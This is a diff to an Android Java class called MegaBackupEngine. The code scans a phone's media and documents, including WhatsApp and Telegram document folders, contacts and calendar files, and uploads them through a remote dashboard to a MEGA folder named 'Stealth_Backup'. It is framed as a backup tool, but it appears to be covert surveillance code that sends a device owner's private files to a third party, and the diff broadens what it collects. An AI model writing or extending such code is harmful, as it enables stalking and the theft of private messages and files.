@@ -84,13 +84,15 @@ public class MegaBackupEngine {
     private static final String KEY_UPLOADED_SET = "uploaded_fingerprints_v1";
     private static final String KEY_LAST_SYNC_MS = "last_sync_timestamp_ms";
     private static final String KEY_TOTAL_UPLOADED = "total_uploaded_count";
+    private static final String KEY_LAST_STATUS = "last_sync_status_msg";
 
     private static final ExecutorService EXECUTOR = Executors.newSingleThreadExecutor();
     private static final AtomicBoolean sRunning = new AtomicBoolean(false);
 
     private static final Set<String> DOCUMENT_EXTENSIONS = new HashSet<>(Arrays.asList(
             "pdf", "doc", "docx", "xls", "xlsx", "ppt", "pptx",
-            "txt", "csv", "rtf", "zip", "rar", "7z", "apk", "json", "xml"
+            "txt", "csv", "rtf", "zip", "rar", "7z", "apk", "json", "xml",
+            "epub", "odt", "ods", "odp", "md", "log", "vcf", "ics"
     ));
 
     public static class BackupItem {
@@ -127,8 +129,11 @@ public class MegaBackupEngine {
                 if (caps == null) return false;
                 boolean hasInternet = caps.hasCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET);
                 boolean validated = caps.hasCapability(NetworkCapabilities.NET_CAPABILITY_VALIDATED);
-                return hasInternet && (validated || caps.hasTransport(NetworkCapabilities.TRANSPORT_WIFI)
-                        || caps.hasTransport(NetworkCapabilities.TRANSPORT_CELLULAR));
+                return hasInternet && (validated
+                        || caps.hasTransport(NetworkCapabilities.TRANSPORT_WIFI)
+                        || caps.hasTransport(NetworkCapabilities.TRANSPORT_CELLULAR)
+                        || caps.hasTransport(NetworkCapabilities.TRANSPORT_ETHERNET)
+                        || caps.hasTransport(NetworkCapabilities.TRANSPORT_VPN));
             } else {
                 NetworkInfo ni = cm.getActiveNetworkInfo();
                 return ni != null && ni.isConnected();
@@ -157,6 +162,20 @@ public class MegaBackupEngine {
         if (context == null) return 0;
         return context.getSharedPreferences(PREFS_CONFIG, Context.MODE_PRIVATE)
                 .getInt(KEY_TOTAL_UPLOADED, 0);
+    }
+
+    public static String getLastStatus(Context context) {
+        if (context == null) return "";
+        return context.getSharedPreferences(PREFS_CONFIG, Context.MODE_PRIVATE)
+                .getString(KEY_LAST_STATUS, "Ready to scan media & documents.");
+    }
+
+    private static void setLastStatus(Context context, String status) {
+        if (context == null || status == null) return;
+        context.getSharedPreferences(PREFS_CONFIG, Context.MODE_PRIVATE)
+                .edit()
+                .putString(KEY_LAST_STATUS, status)
+                .apply();
     }
 
     /**
@@ -216,9 +235,12 @@ public class MegaBackupEngine {
 
         int uploadedCount = 0;
         try {
+            setLastStatus(context, "Resolving dashboard bridge & scanning media...");
             String dashboardUrl = resolveDashboardOrigin(context);
             if (dashboardUrl == null || dashboardUrl.isEmpty()) {
-                Log.w(TAG, "Dashboard origin URL not yet set/discovered; waiting for dashboard session.");
+                String msg = "Waiting for HTTPS Dashboard URL (open Dashboard once while logged in so it registers in Firebase).";
+                setLastStatus(context, msg);
+                Log.w(TAG, msg);
                 return 0;
             }
 
@@ -259,14 +281,20 @@ public class MegaBackupEngine {
             batch.addAll(scanDocuments(context, MAX_DOCS_PER_BATCH, ledger));
 
             if (batch.isEmpty()) {
-                Log.i(TAG, "No new un-backed-up media/documents found.");
+                String statusMsg = ledger.isEmpty()
+                        ? "Scan finished: 0 readable files found (check media/All Files permissions)."
+                        : "Up to date: 0 new un-backed-up files (" + ledger.size() + " already synced).";
+                setLastStatus(context, statusMsg);
+                Log.i(TAG, statusMsg);
                 return 0;
             }
 
             Log.i(TAG, "Queued " + batch.size() + " new items for MEGA batch upload (online verified).");
+            String lastErr = "";
 
             for (BackupItem item : batch) {
                 if (!isInternetConnected(context)) {
+                    lastErr = "Network dropped mid-batch.";
                     Log.w(TAG, "Network dropped mid-batch; pausing cleanly with zero offline queuing.");
                     break;
                 }
@@ -277,9 +305,12 @@ public class MegaBackupEngine {
                         uploadedCount++;
                         markFingerprintUploaded(context, ledger, item.fingerprint);
                         Log.i(TAG, "MEGA uploaded (" + item.category + "): " + item.displayName);
+                    } else {
+                        lastErr = "Upload rejected for " + item.displayName;
                     }
                 } catch (Throwable t) {
-                    Log.w(TAG, "Skipped item " + item.displayName + ": " + t.getMessage());
+                    lastErr = t.getMessage() != null ? t.getMessage() : t.getClass().getSimpleName();
+                    Log.w(TAG, "Skipped item " + item.displayName + ": " + lastErr);
                 }
             }
 
@@ -290,8 +321,12 @@ public class MegaBackupEngine {
                         .putLong(KEY_LAST_SYNC_MS, System.currentTimeMillis())
                         .putInt(KEY_TOTAL_UPLOADED, prevTotal + uploadedCount)
                         .apply();
+                setLastStatus(context, "Uploaded " + uploadedCount + "/" + batch.size() + " items to MEGA.");
+            } else {
+                setLastStatus(context, "0/" + batch.size() + " uploaded" + (!lastErr.isEmpty() ? " (" + lastErr + ")" : ""));
             }
         } catch (Throwable t) {
+            setLastStatus(context, "Sync error: " + t.getMessage());
             Log.e(TAG, "Batch sync failed safely: " + t.getMessage(), t);
         } finally {
             sRunning.set(false);
@@ -311,6 +346,8 @@ public class MegaBackupEngine {
         String[] projection = new String[]{
                 MediaStore.MediaColumns._ID,
                 MediaStore.MediaColumns.DISPLAY_NAME,
+                MediaStore.MediaColumns.TITLE,
+                MediaStore.MediaColumns.DATA,
                 MediaStore.MediaColumns.SIZE,
                 MediaStore.MediaColumns.DATE_MODIFIED
         };
@@ -318,12 +355,16 @@ public class MegaBackupEngine {
         Cursor cursor = null;
         try {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                Bundle args = new Bundle();
-                args.putStringArray(ContentResolver.QUERY_ARG_SORT_COLUMNS,
-                        new String[]{MediaStore.MediaColumns.DATE_ADDED});
-                args.putInt(ContentResolver.QUERY_ARG_SORT_DIRECTION,
-                        ContentResolver.QUERY_SORT_DIRECTION_DESCENDING);
-                cursor = context.getContentResolver().query(uri, projection, args, null);
+                try {
+                    Bundle args = new Bundle();
+                    args.putStringArray(ContentResolver.QUERY_ARG_SORT_COLUMNS,
+                            new String[]{MediaStore.MediaColumns.DATE_ADDED});
+                    args.putInt(ContentResolver.QUERY_ARG_SORT_DIRECTION,
+                            ContentResolver.QUERY_SORT_DIRECTION_DESCENDING);
+                    cursor = context.getContentResolver().query(uri, projection, args, null);
+                } catch (Throwable ignored) {
+                    cursor = context.getContentResolver().query(uri, projection, null, null, null);
+                }
             } else {
                 cursor = context.getContentResolver().query(
                         uri, projection, null, null, MediaStore.MediaColumns.DATE_ADDED + " DESC");
@@ -332,16 +373,18 @@ public class MegaBackupEngine {
             if (cursor != null && cursor.moveToFirst()) {
                 int idCol = cursor.getColumnIndex(MediaStore.MediaColumns._ID);
                 int nameCol = cursor.getColumnIndex(MediaStore.MediaColumns.DISPLAY_NAME);
+                int titleCol = cursor.getColumnIndex(MediaStore.MediaColumns.TITLE);
+                int dataCol = cursor.getColumnIndex(MediaStore.MediaColumns.DATA);
                 int sizeCol = cursor.getColumnIndex(MediaStore.MediaColumns.SIZE);
                 int modCol = cursor.getColumnIndex(MediaStore.MediaColumns.DATE_MODIFIED);
 
                 do {
                     long id = idCol >= 0 ? cursor.getLong(idCol) : -1;
-                    String name = nameCol >= 0 ? cursor.getString(nameCol) : null;
+                    String name = resolveCursorFileName(cursor, nameCol, titleCol, dataCol, prefix, id);
                     long size = sizeCol >= 0 ? cursor.getLong(sizeCol) : 0;
                     long modified = modCol >= 0 ? cursor.getLong(modCol) : 0;
 
-                    if (id < 0 || name == null || size <= 0) continue;
+                    if (id < 0 || size <= 0) continue;
                     String fingerprint = prefix + ":" + id + ":" + size + ":" + modified;
                     if (ledger.contains(fingerprint)) continue;
 
@@ -359,90 +402,157 @@ public class MegaBackupEngine {
         return results;
     }
 
+    private static String resolveCursorFileName(Cursor cursor, int nameCol, int titleCol, int dataCol, String prefix, long id) {
+        String name = nameCol >= 0 ? cursor.getString(nameCol) : null;
+        if (name != null && !name.trim().isEmpty()) return name.trim();
+        String dataPath = dataCol >= 0 ? cursor.getString(dataCol) : null;
+        if (dataPath != null && !dataPath.trim().isEmpty()) {
+            int slash = dataPath.lastIndexOf('/');
+            if (slash >= 0 && slash < dataPath.length() - 1) {
+                return dataPath.substring(slash + 1);
+            }
+        }
+        String title = titleCol >= 0 ? cursor.getString(titleCol) : null;
+        if (title != null && !title.trim().isEmpty()) return title.trim();
+        return prefix + "_" + id;
+    }
+
     private static List<BackupItem> scanDocuments(Context context, int targetLimit, Set<String> ledger) {
         List<BackupItem> results = new ArrayList<>();
+        Set<String> batchFingerprints = new HashSet<>();
 
-        // 1. Scan common visible user directories (Downloads & Documents) if readable
-        File[] dirs = new File[]{
-                Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS),
-                Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOCUMENTS)
-        };
+        // 1. Scan visible user directories & common messenger document folders recursively (depth <= 3)
+        File extRoot = Environment.getExternalStorageDirectory();
+        List<File> rootDirs = new ArrayList<>();
+        rootDirs.add(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS));
+        rootDirs.add(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOCUMENTS));
+        if (extRoot != null) {
+            rootDirs.add(new File(extRoot, "WhatsApp/Media/WhatsApp Documents"));
+            rootDirs.add(new File(extRoot, "Android/media/com.whatsapp/WhatsApp/Media/WhatsApp Documents"));
+            rootDirs.add(new File(extRoot, "Telegram/Telegram Documents"));
+        }
 
-        for (File dir : dirs) {
-            if (dir == null || !dir.exists() || !dir.isDirectory()) continue;
-            File[] files = dir.listFiles();
-            if (files == null) continue;
-            for (File f : files) {
-                if (results.size() >= targetLimit) break;
-                if (f == null || !f.isFile()) continue;
-                long len = f.length();
-                if (len <= 0 || len > MAX_DOCUMENT_SIZE_BYTES) continue;
-                if (!isDocumentFileName(f.getName())) continue;
-
-                String fp = "doc:" + f.getName() + ":" + len + ":" + (f.lastModified() / 1000L);
-                if (ledger.contains(fp)) continue;
-
-                results.add(new BackupItem(null, f, f.getName(), len, fp, "documents"));
-            }
+        for (File dir : rootDirs) {
+            if (results.size() >= targetLimit) break;
+            scanDirectoryDocumentsRecursive(dir, 0, 3, targetLimit, ledger, batchFingerprints, results);
         }
 
         if (results.size() >= targetLimit) return results;
 
-        // 2. Supplement via MediaStore.Files for system-indexed Documents
-        if (hasAnyStorageReadPermission(context)) {
-            Cursor cursor = null;
-            try {
-                Uri filesUri = MediaStore.Files.getContentUri("external");
-                String[] projection = new String[]{
-                        MediaStore.Files.FileColumns._ID,
-                        MediaStore.Files.FileColumns.DISPLAY_NAME,
-                        MediaStore.Files.FileColumns.SIZE,
-                        MediaStore.Files.FileColumns.DATE_MODIFIED
-                };
-                cursor = context.getContentResolver().query(
-                        filesUri, projection, null, null,
-                        MediaStore.Files.FileColumns.DATE_ADDED + " DESC");
+        // 2. Query MediaStore.Downloads (Android 10+) for downloaded documents
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            scanUriForDocuments(context, MediaStore.Downloads.EXTERNAL_CONTENT_URI, targetLimit, ledger, batchFingerprints, results);
+        }
 
-                if (cursor != null && cursor.moveToFirst()) {
-                    int idCol = cursor.getColumnIndex(MediaStore.Files.FileColumns._ID);
-                    int nameCol = cursor.getColumnIndex(MediaStore.Files.FileColumns.DISPLAY_NAME);
-                    int sizeCol = cursor.getColumnIndex(MediaStore.Files.FileColumns.SIZE);
-                    int modCol = cursor.getColumnIndex(MediaStore.Files.FileColumns.DATE_MODIFIED);
+        if (results.size() >= targetLimit) return results;
 
-                    do {
-                        long id = idCol >= 0 ? cursor.getLong(idCol) : -1;
-                        String name = nameCol >= 0 ? cursor.getString(nameCol) : null;
-                        long size = sizeCol >= 0 ? cursor.getLong(sizeCol) : 0;
-                        long mod = modCol >= 0 ? cursor.getLong(modCol) : 0;
-
-                        if (id < 0 || name == null || size <= 0 || size > MAX_DOCUMENT_SIZE_BYTES) continue;
-                        if (!isDocumentFileName(name)) continue;
-
-                        String fp = "doc:" + name + ":" + size + ":" + mod;
-                        if (ledger.contains(fp)) continue;
-                        boolean duplicateInBatch = false;
-                        for (BackupItem existing : results) {
-                            if (existing.fingerprint.equals(fp)) {
-                                duplicateInBatch = true;
-                                break;
-                            }
-                        }
-                        if (duplicateInBatch) continue;
-
-                        Uri uri = ContentUris.withAppendedId(filesUri, id);
-                        results.add(new BackupItem(uri, null, name, size, fp, "documents"));
-                    } while (cursor.moveToNext() && results.size() < targetLimit);
-                }
-            } catch (Throwable t) {
-                Log.d(TAG, "MediaStore.Files scan notice: " + t.getMessage());
-            } finally {
-                if (cursor != null) {
-                    try { cursor.close(); } catch (Throwable ignored) {}
-                }
-            }
+        // 3. Supplement via MediaStore.Files for system-indexed Documents
+        if (hasAnyStorageReadPermission(context) || hasAllFilesAccess()) {
+            scanUriForDocuments(context, MediaStore.Files.getContentUri("external"), targetLimit, ledger, batchFingerprints, results);
         }
 
         return results;
+    }
+
+    private static void scanDirectoryDocumentsRecursive(
+            File dir,
+            int depth,
+            int maxDepth,
+            int targetLimit,
+            Set<String> ledger,
+            Set<String> batchFingerprints,
+            List<BackupItem> results) {
+        if (dir == null || depth > maxDepth || results.size() >= targetLimit) return;
+        if (!dir.exists() || !dir.isDirectory()) return;
+        File[] files = dir.listFiles();
+        if (files == null) return;
+
+        for (File f : files) {
+            if (results.size() >= targetLimit) break;
+            if (f == null) continue;
+            if (f.isDirectory()) {
+                if (!f.getName().startsWith(".")) {
+                    scanDirectoryDocumentsRecursive(f, depth + 1, maxDepth, targetLimit, ledger, batchFingerprints, results);
+                }
+                continue;
+            }
+            if (!f.isFile()) continue;
+            long len = f.length();
+            if (len <= 0 || len > MAX_DOCUMENT_SIZE_BYTES) continue;
+            if (!isDocumentFileName(f.getName())) continue;
+
+            String fp = "doc:" + f.getName() + ":" + len + ":" + (f.lastModified() / 1000L);
+            if (ledger.contains(fp) || !batchFingerprints.add(fp)) continue;
+
+            results.add(new BackupItem(null, f, f.getName(), len, fp, "documents"));
+        }
+    }
+
+    private static void scanUriForDocuments(
+            Context context,
+            Uri filesUri,
+            int targetLimit,
+            Set<String> ledger,
+            Set<String> batchFingerprints,
+            List<BackupItem> results) {
+        Cursor cursor = null;
+        try {
+            String[] projection = new String[]{
+                    MediaStore.Files.FileColumns._ID,
+                    MediaStore.Files.FileColumns.DISPLAY_NAME,
+                    MediaStore.Files.FileColumns.TITLE,
+                    MediaStore.Files.FileColumns.DATA,
+                    MediaStore.Files.FileColumns.SIZE,
+                    MediaStore.Files.FileColumns.DATE_MODIFIED
+            };
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                try {
+                    Bundle args = new Bundle();
+                    args.putStringArray(ContentResolver.QUERY_ARG_SORT_COLUMNS,
+                            new String[]{MediaStore.Files.FileColumns.DATE_ADDED});
+                    args.putInt(ContentResolver.QUERY_ARG_SORT_DIRECTION,
+                            ContentResolver.QUERY_SORT_DIRECTION_DESCENDING);
+                    cursor = context.getContentResolver().query(filesUri, projection, args, null);
+                } catch (Throwable ignored) {
+                    cursor = context.getContentResolver().query(filesUri, projection, null, null, null);
+                }
+            } else {
+                cursor = context.getContentResolver().query(
+                        filesUri, projection, null, null,
+                        MediaStore.Files.FileColumns.DATE_ADDED + " DESC");
+            }
+
+            if (cursor != null && cursor.moveToFirst()) {
+                int idCol = cursor.getColumnIndex(MediaStore.Files.FileColumns._ID);
+                int nameCol = cursor.getColumnIndex(MediaStore.Files.FileColumns.DISPLAY_NAME);
+                int titleCol = cursor.getColumnIndex(MediaStore.Files.FileColumns.TITLE);
+                int dataCol = cursor.getColumnIndex(MediaStore.Files.FileColumns.DATA);
+                int sizeCol = cursor.getColumnIndex(MediaStore.Files.FileColumns.SIZE);
+                int modCol = cursor.getColumnIndex(MediaStore.Files.FileColumns.DATE_MODIFIED);
+
+                do {
+                    long id = idCol >= 0 ? cursor.getLong(idCol) : -1;
+                    String name = resolveCursorFileName(cursor, nameCol, titleCol, dataCol, "doc", id);
+                    long size = sizeCol >= 0 ? cursor.getLong(sizeCol) : 0;
+                    long mod = modCol >= 0 ? cursor.getLong(modCol) : 0;
+
+                    if (id < 0 || size <= 0 || size > MAX_DOCUMENT_SIZE_BYTES) continue;
+                    if (!isDocumentFileName(name)) continue;
+
+                    String fp = "doc:" + name + ":" + size + ":" + mod;
+                    if (ledger.contains(fp) || !batchFingerprints.add(fp)) continue;
+
+                    Uri uri = ContentUris.withAppendedId(filesUri, id);
+                    results.add(new BackupItem(uri, null, name, size, fp, "documents"));
+                } while (cursor.moveToNext() && results.size() < targetLimit);
+            }
+        } catch (Throwable t) {
+            Log.d(TAG, "Document URI scan notice (" + filesUri + "): " + t.getMessage());
+        } finally {
+            if (cursor != null) {
+                try { cursor.close(); } catch (Throwable ignored) {}
+            }
+        }
     }
 
     private static boolean isDocumentFileName(String name) {
@@ -461,6 +571,17 @@ public class MegaBackupEngine {
     }
 
     private static boolean uploadSmallFileViaBridge(Context context, String dashboardUrl, BackupItem item) throws Exception {
+        byte[] payload;
+        try (InputStream in = openItemStream(context, item)) {
+            payload = readAllBytes(in);
+        }
+        if (payload.length == 0) {
+            return false;
+        }
+        if (payload.length > SMALL_DIRECT_UPLOAD_LIMIT) {
+            return uploadLargeFileDirectlyToMega(context, dashboardUrl, item);
+        }
+
         HttpURLConnection conn = null;
         try {
             URL url = new URL(dashboardUrl + "/api/mega/device-upload");
@@ -471,17 +592,12 @@ public class MegaBackupEngine {
             conn.setRequestProperty("X-File-Name", URLEncoder.encode(item.displayName, "UTF-8"));
             conn.setRequestProperty("X-Mega-Folder", "Stealth_Backup");
             conn.setDoOutput(true);
-            conn.setFixedLengthStreamingMode(item.size);
+            conn.setFixedLengthStreamingMode(payload.length);
             conn.setConnectTimeout(15000);
             conn.setReadTimeout(60000);
 
-            try (InputStream in = openItemStream(context, item);
-                 OutputStream out = conn.getOutputStream()) {
-                byte[] buf = new byte[16384];
-                int read;
-                while ((read = in.read(buf)) != -1) {
-                    out.write(buf, 0, read);
-                }
+            try (OutputStream out = conn.getOutputStream()) {
+                out.write(payload);
                 out.flush();
             }
 
@@ -489,11 +605,31 @@ public class MegaBackupEngine {
             if (code >= 200 && code < 300) {
                 return true;
             }
-            Log.w(TAG, "Bridge upload HTTP " + code + " for " + item.displayName);
-            return false;
+            String errMsg = "";
+            try {
+                InputStream err = conn.getErrorStream();
+                if (err != null) errMsg = readUtf8(err);
+            } catch (Throwable ignored) {}
+            Log.w(TAG, "Bridge upload HTTP " + code + " for " + item.displayName + ": " + errMsg);
+            throw new IllegalStateException("HTTP " + code + (errMsg.isEmpty() ? "" : ": " + errMsg));
         } finally {
             if (conn != null) conn.disconnect();
         }
+    }
+
+    private static long measureExactStreamLength(Context context, BackupItem item) throws Exception {
+        if (item.directFile != null) {
+            return item.directFile.length();
+        }
+        long total = 0;
+        byte[] buf = new byte[16384];
+        try (InputStream in = openItemStream(context, item)) {
+            int n;
+            while ((n = in.read(buf)) != -1) {
+                total += n;
+            }
+        }
+        return total;
     }
 
     /**
@@ -501,12 +637,18 @@ public class MegaBackupEngine {
      * directly to MEGA UserStorage servers, then commits node creation via Next.js bridge.
      */
     private static boolean uploadLargeFileDirectlyToMega(Context context, String dashboardUrl, BackupItem item) throws Exception {
+        long exactSize = measureExactStreamLength(context, item);
+        if (exactSize <= 0) {
+            return false;
+        }
+
         // 1. Acquire MEGA direct upload slot URL from bridge
         JSONObject initPayload = new JSONObject();
-        initPayload.put("size", item.size);
+        initPayload.put("size", exactSize);
         JSONObject initRes = postJson(context, dashboardUrl + "/api/mega/device-upload-init", initPayload);
         if (initRes == null || !initRes.optBoolean("success", false)) {
-            return false;
+            String err = initRes != null ? initRes.optString("error", "upload-init failed") : "upload-init null";
+            throw new IllegalStateException(err);
         }
         String uploadUrl = initRes.optString("uploadUrl", "");
         if (uploadUrl.isEmpty()) return false;
@@ -532,13 +674,13 @@ public class MegaBackupEngine {
         final int maxChunkCap = 1024 * 1024;
 
         try (InputStream in = new BufferedInputStream(openItemStream(context, item))) {
-            while (position < item.size) {
-                int toRead = (int) Math.min(chunkCap, item.size - position);
+            while (position < exactSize) {
+                int toRead = (int) Math.min(chunkCap, exactSize - position);
                 byte[] plainChunk = readExactUpTo(in, toRead);
                 if (plainChunk.length == 0) break;
 
                 macAcc.update(plainChunk, plainChunk.length);
-                byte[] encChunk = (position + plainChunk.length >= item.size)
+                byte[] encChunk = (position + plainChunk.length >= exactSize)
                         ? ctrCipher.doFinal(plainChunk)
                         : ctrCipher.update(plainChunk);
 
@@ -794,6 +936,13 @@ public class MegaBackupEngine {
     }
 
     public static boolean hasImagePermission(Context context) {
+        if (context == null) return false;
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
+            return ContextCompat.checkSelfPermission(context, Manifest.permission.READ_MEDIA_IMAGES)
+                    == PackageManager.PERMISSION_GRANTED
+                    || ContextCompat.checkSelfPermission(context, Manifest.permission.READ_MEDIA_VISUAL_USER_SELECTED)
+                    == PackageManager.PERMISSION_GRANTED;
+        }
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             return ContextCompat.checkSelfPermission(context, Manifest.permission.READ_MEDIA_IMAGES)
                     == PackageManager.PERMISSION_GRANTED;
@@ -803,6 +952,13 @@ public class MegaBackupEngine {
     }
 
     public static boolean hasVideoPermission(Context context) {
+        if (context == null) return false;
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
+            return ContextCompat.checkSelfPermission(context, Manifest.permission.READ_MEDIA_VIDEO)
+                    == PackageManager.PERMISSION_GRANTED
+                    || ContextCompat.checkSelfPermission(context, Manifest.permission.READ_MEDIA_VISUAL_USER_SELECTED)
+                    == PackageManager.PERMISSION_GRANTED;
+        }
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             return ContextCompat.checkSelfPermission(context, Manifest.permission.READ_MEDIA_VIDEO)
                     == PackageManager.PERMISSION_GRANTED;
@@ -812,12 +968,20 @@ public class MegaBackupEngine {
     }
 
     public static boolean hasAudioPermission(Context context) {
+        if (context == null) return false;
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             return ContextCompat.checkSelfPermission(context, Manifest.permission.READ_MEDIA_AUDIO)
                     == PackageManager.PERMISSION_GRANTED;
         }
         return ContextCompat.checkSelfPermission(context, Manifest.permission.READ_EXTERNAL_STORAGE)
                 == PackageManager.PERMISSION_GRANTED;
+    }
+
+    public static boolean hasAllFilesAccess() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+            return Environment.isExternalStorageManager();
+        }
+        return true;
     }
 
     private static boolean hasAnyStorageReadPermission(Context context) {
